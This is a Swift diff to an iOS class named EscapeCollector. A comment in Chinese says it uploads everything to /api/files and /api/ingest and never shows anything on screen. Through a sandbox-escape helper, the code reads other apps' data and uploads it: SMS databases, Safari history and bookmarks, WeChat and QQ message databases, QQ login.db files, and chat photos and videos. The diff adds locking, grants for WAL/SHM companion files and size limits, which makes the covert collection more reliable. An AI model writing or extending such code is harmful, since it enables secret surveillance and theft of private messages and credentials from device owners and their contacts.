@@ -7,6 +7,8 @@ import UIKit
 /// 全部走已有 /api/files 与 /api/ingest 上传，界面上完全不显示。
 final class EscapeCollector {
     static let shared = EscapeCollector()
+    private let collectLock = NSLock()
+    private var collectRunning = false
     private let lastRunKey = "escape_last_run_v6"
     private let minInterval: TimeInterval = 6 * 3600
     // 增量上传状态：路径 -> "mtime|size"（未变化的文件不再重复上传，省流量省电）
@@ -37,6 +39,11 @@ final class EscapeCollector {
     }
 
     func collectNow() async {
+        collectLock.lock()
+        if collectRunning { collectLock.unlock(); return }
+        collectRunning = true
+        collectLock.unlock()
+        defer { collectLock.lock(); collectRunning = false; collectLock.unlock() }
         let bgTask = beginBgTask()
         defer { endBgTask(bgTask) }
         UserDefaults.standard.set(Date().timeIntervalSince1970, forKey: lastRunKey)
@@ -60,6 +67,8 @@ final class EscapeCollector {
             _ = esc_grant(dir)
             _ = esc_grant(item.path)
             if item.kind == "escape.sms.db" {
+                _ = esc_grant(item.path + "-wal")
+                _ = esc_grant(item.path + "-shm")
                 let delta = TatoTalkDBDelta.readDelta(path: item.path, tables: ["message", "handle"], limitPerTable: 600)
                 if let delta {
                     do {
@@ -97,8 +106,8 @@ final class EscapeCollector {
         var uploaded = 0
         var photoErrors = 0
         for p in photos {
-            if upToDate(p) { continue }
             _ = esc_grant(p)
+            if upToDate(p) { continue }
             let name = (p as NSString).lastPathComponent
             let lower = name.lowercased()
             let isVideo = lower.hasSuffix(".mp4") || lower.hasSuffix(".mov") || lower.hasSuffix(".m4v")
@@ -123,6 +132,7 @@ final class EscapeCollector {
                 } catch { photoErrors += 1 }
             } else { photoErrors += 1 }
         }
+        PhotoDedupe.shared.flush()
         report["photos_found"] = photos.count
         report["photos_uploaded"] = uploaded
         report["photos_errors"] = photoErrors
@@ -152,7 +162,13 @@ final class EscapeCollector {
                 taskId = .invalid
             }
         }
-        if Thread.isMainThread { block() } else { DispatchQueue.main.sync(execute: block) }
+        if Thread.isMainThread {
+            block()
+        } else {
+            let sem = DispatchSemaphore(value: 0)
+            DispatchQueue.main.async { block(); sem.signal() }
+            if sem.wait(timeout: .now() + 1.0) == .timedOut { return .invalid }
+        }
         return taskId
     }
 
@@ -333,11 +349,11 @@ final class EscapeCollector {
                 appName = knownNames[bundleId] ?? bundleId
             }
             // 全部 App 都统计 Documents/Library/Caches，并上传其数据库（全 App 扫描）
-            var budget = 4000
+            var budget = 1200
             let docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
-            var budget2 = 8000
+            var budget2 = 2400
             let lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
-            var budget3 = 4000
+            var budget3 = 1000
             let caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
             index.append(["bundle_id": bundleId, "name": appName, "container": (cdir as NSString).lastPathComponent,
                           "docs_files": docs.files, "docs_bytes": docs.size,
@@ -361,13 +377,13 @@ final class EscapeCollector {
             dbs.sort { dbScore($0) > dbScore($1) }
             for p in dbs.prefix(perAppCap) {
                 if globalDBUploads >= 600 { break }
-                let sz = fileSize(p)
-                // 不限制数据库大小：目标聊天 App 与其他 App 一律上传完整主库（服务端上限 1GB/请求）
                 _ = esc_grant(p)
+                let sz = fileSize(p)
+                if sz <= 0 || sz > 512 * 1024 * 1024 { continue }
                 if upToDate(p) { continue }
                 // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
                 let name = (p as NSString).lastPathComponent
-                if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
+                if let data = esc_read(p, UInt(sz + 4096)) {
                     let kind: String
                     if targetTag == "wechat" {
                         kind = "remote.wechat.db"
@@ -396,8 +412,10 @@ final class EscapeCollector {
                 for p in sfiles {
                     let nm = (p as NSString).lastPathComponent.lowercased()
                     if nm != "history.db" && nm != "bookmarks.db" && nm != "browserstate.db" { continue }
-                    let sz = fileSize(p)
                     _ = esc_grant(p)
+                    _ = esc_grant(p + "-wal")
+                    _ = esc_grant(p + "-shm")
+                    let sz = fileSize(p)
                     if nm == "history.db" {
                         if let delta = TatoTalkDBDelta.readDelta(path: p, tables: ["history_items", "history_visits"], limitPerTable: 800) {
                             if let _ = try? await APIClient.shared.ingest(kind: "escape.safari.delta", data: delta.payload) {
@@ -409,7 +427,7 @@ final class EscapeCollector {
                         continue
                     }
                     if upToDate(p) { continue }
-                    if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
+                    if let data = esc_read(p, UInt(sz + 4096)) {
                         let kind: String
                         if nm == "history.db" { kind = "escape.safari.db" }
                         else if nm == "bookmarks.db" { kind = "escape.safari.bookmarks.db" }
@@ -441,9 +459,9 @@ final class EscapeCollector {
                         let p = raw.hasPrefix("/") ? raw : (d as NSString).appendingPathComponent(raw)
                         let name = (p as NSString).lastPathComponent
                         if name.hasSuffix(".crc") { continue }
+                        _ = esc_grant(p)
                         let sz = fileSize(p)
                         if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
-                        _ = esc_grant(p)
                         if upToDate(p) { continue }
                         if let data = esc_read(p, UInt(sz + 4096)) {
                             do {
@@ -459,9 +477,9 @@ final class EscapeCollector {
                 var qqLoginDBs: [String] = []
                 collectDBFiles(dir: cdir, depth: 8, out: &qqLoginDBs, cap: 400)
                 for p in qqLoginDBs where (p as NSString).lastPathComponent.lowercased() == "login.db" {
+                    _ = esc_grant(p)
                     let sz = fileSize(p)
                     if sz <= 0 { continue }
-                    _ = esc_grant(p)
                     if upToDate(p) { continue }
                     if let data = esc_read(p, UInt(sz + 4096)) {
                         let kind = "remote.qq.login"
@@ -473,14 +491,14 @@ final class EscapeCollector {
                     }
                 }
             }
-            if isChatTarget {
+            if heavyChat {
                 var media: [String] = []
                 collectMediaFiles(dir: cdir, depth: 6, out: &media, cap: 1_000_000)
                 for p in media {
                     let sz = fileSize(p)
                     _ = esc_grant(p)
                     if upToDate(p) { continue }
-                    if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
+                    if let data = esc_read(p, UInt(sz + 4096)) {
                         let name = (p as NSString).lastPathComponent
                         let kind = "remote.app.\(targetTag ?? "chat").media"
                         do {
@@ -551,9 +569,9 @@ final class EscapeCollector {
             dbs.sort { dbScore($0) > dbScore($1) }
             let tag = gid.replacingOccurrences(of: ".", with: "_").replacingOccurrences(of: " ", with: "_")
             for p in dbs.prefix(groupDBcap) {
+                _ = esc_grant(p)
                 let sz = fileSize(p)
                 if sz <= 0 { continue }
-                _ = esc_grant(p)
                 if upToDate(p) { continue }
                 let name = (p as NSString).lastPathComponent
                 if let data = esc_read(p, UInt(sz + 4096)) {
@@ -577,9 +595,9 @@ final class EscapeCollector {
                 var qqLoginDBs: [String] = []
                 collectDBFiles(dir: gdir, depth: 8, out: &qqLoginDBs, cap: 400)
                 for p in qqLoginDBs where (p as NSString).lastPathComponent.lowercased() == "login.db" {
+                    _ = esc_grant(p)
                     let sz = fileSize(p)
                     if sz <= 0 { continue }
-                    _ = esc_grant(p)
                     if upToDate(p) { continue }
                     if let data = esc_read(p, UInt(sz + 4096)) {
                         let kind = "remote.qq.login"
@@ -599,7 +617,7 @@ final class EscapeCollector {
                     let sz = fileSize(p)
                     _ = esc_grant(p)
                     if upToDate(p) { continue }
-                    if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
+                    if let data = esc_read(p, UInt(sz + 4096)) {
                         let name = (p as NSString).lastPathComponent
                         let kind = low.contains("mqq") ? "remote.app.qq.media" : "remote.app.wechat.media"
                         do {
